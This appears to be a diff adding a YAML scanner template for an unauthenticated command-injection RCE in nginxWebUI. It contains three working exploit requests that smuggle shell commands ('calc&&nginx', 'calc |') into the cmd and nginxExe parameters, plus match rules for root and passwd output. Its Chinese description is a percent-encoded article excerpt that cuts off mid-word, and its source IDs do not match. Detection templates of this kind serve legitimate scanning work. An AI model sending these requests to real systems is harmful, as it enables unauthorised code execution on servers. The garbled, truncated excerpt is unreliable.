@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-19476'
+Name: 'nginxWebUI runCmd 未授权远程代码执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/AdminPage/remote/cmdOver'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+      Referer: http://127.0.0.1:8080/adminPage/remote
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      remoteId=local&cmd=start calc%26%26nginx&interval=1
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/Api/nginx/runNginxCmd'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+      Referer: http://127.0.0.1:8080/adminPage/remote
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      cmd=calc%26%26nginx
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/AdminPage/conf/reload?nginxExe=calc%20%7C'
+    Headers: |-
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+      Referer: http://127.0.0.1:8080/adminPage/remote
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】nginxWebUI runCmd 未授权远程代码执行
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EnginxWebUI runCmd 未授权远程代码执行%3C/h1%3E
+  %3Cp%3EGoTTY 火线Zone 2023-07-07 17:40%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838092490181.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838093818514.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E01%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞简介%3C/strong%3E%3C/p%3E
+  %3Cp%3E之前对 nginxWebUI 进行过搭建和审计，但是当时仅仅关注到了后台的一些命令执行漏洞，最近爆出了未授权远程代码执行，再一次进行搭建环境和分析。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E02%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E环境搭建%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://github.com/cym1102/nginxWebUI/releases/download/3.4.8/nginxWebUI-3.4.8.jar
+  java -jar -Dfile.encoding=UTF-8 D:/home/nginxWebUI/nginxWebUI-3.4.8.jar --server.port=8080 --project.home=D:/home/nginxWebUI/
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838093878746.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838094927405.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E‍%3C/p%3E
+  %3Cp%3E%3Cstrong%3E03%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞复现%3C/strong%3E%3C/p%3E
+  %3Cp%3E我们利用网上公开的payload 进行测试%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eht
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-50572）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=150572
+  https://github.com/gelusus/wxvl
+  https://github.com/cym1102/nginxWebUI/releases/download/3.4.8/nginxWebUI-3.4.8.jar
+  http://mp.weixin.qq.com/s?__biz=MzI2NDQ5NTQzOQ==&mid=2247498492&idx=1&sn=e9a8d1541c8e7837f9d792cb9edae99d&chksm=eaa972dcdddefbcac292efb3aa2d9eada1bf419ee3860d0a482a9d94de1ec57f4aa6003ef1b1&scene=21#wechat_redirect
+  http://mp.weixin.qq.com/s?__biz=MzI2NDQ5NTQzOQ==&mid=2247498451&idx=1&sn=802bf79f9b6a84f6b383001e0dbc6bee&chksm=eaa972f3dddefbe52e2ef19704549322769673526b5019ab76c52fc31d4d553dcb76251d38df&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: nginxWebUI runCmd 未授权远程代码执行
+    Description: |
+      【语料描述】nginxWebUI runCmd 未授权远程代码执行
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EnginxWebUI runCmd 未授权远程代码执行%3C/h1%3E
+      %3Cp%3EGoTTY 火线Zone 2023-07-07 17:40%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838092490181.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838093818514.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E01%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞简介%3C/strong%3E%3C/p%3E
+      %3Cp%3E之前对 nginxWebUI 进行过搭建和审计，但是当时仅仅关注到了后台的一些命令执行漏洞，最近爆出了未授权远程代码执行，再一次进行搭建环境和分析。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E02%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E环境搭建%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://github.com/cym1102/nginxWebUI/releases/download/3.4.8/nginxWebUI-3.4.8.jar
+      java -jar -Dfile.encoding=UTF-8 D:/home/nginxWebUI/nginxWebUI-3.4.8.jar --server.port=8080 --project.home=D:/home/nginxWebUI/
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838093878746.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745838094927405.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E‍%3C/p%3E
+      %3Cp%3E%3Cstrong%3E03%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞复现%3C/strong%3E%3C/p%3E
+      %3Cp%3E我们利用网上公开的payload 进行测试%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eht
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-50572）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-50572)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-50572). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
